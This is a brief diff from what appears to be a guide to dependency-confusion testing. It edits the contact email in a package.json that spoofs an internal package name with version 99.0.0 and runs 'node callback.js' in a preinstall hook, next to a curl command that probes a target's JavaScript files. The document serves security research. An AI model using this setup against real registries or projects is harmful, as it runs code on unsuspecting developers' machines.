@@ -323,7 +323,7 @@ curl -s https://target.com/static/js/ 2>/dev/null | \
 {
   "name": "target-internal-pkg",
   "version": "99.0.0",
-  "description": "SECURITY RESEARCH - Dependency Confusion Test by [YourName]. Contact: <EMAIL-REDACTED>",
+  "description": "SECURITY RESEARCH - Dependency Confusion Test by [YourName]. Contact: security@yourcompany.com",
   "scripts": {
     "preinstall": "node callback.js || true"
   }
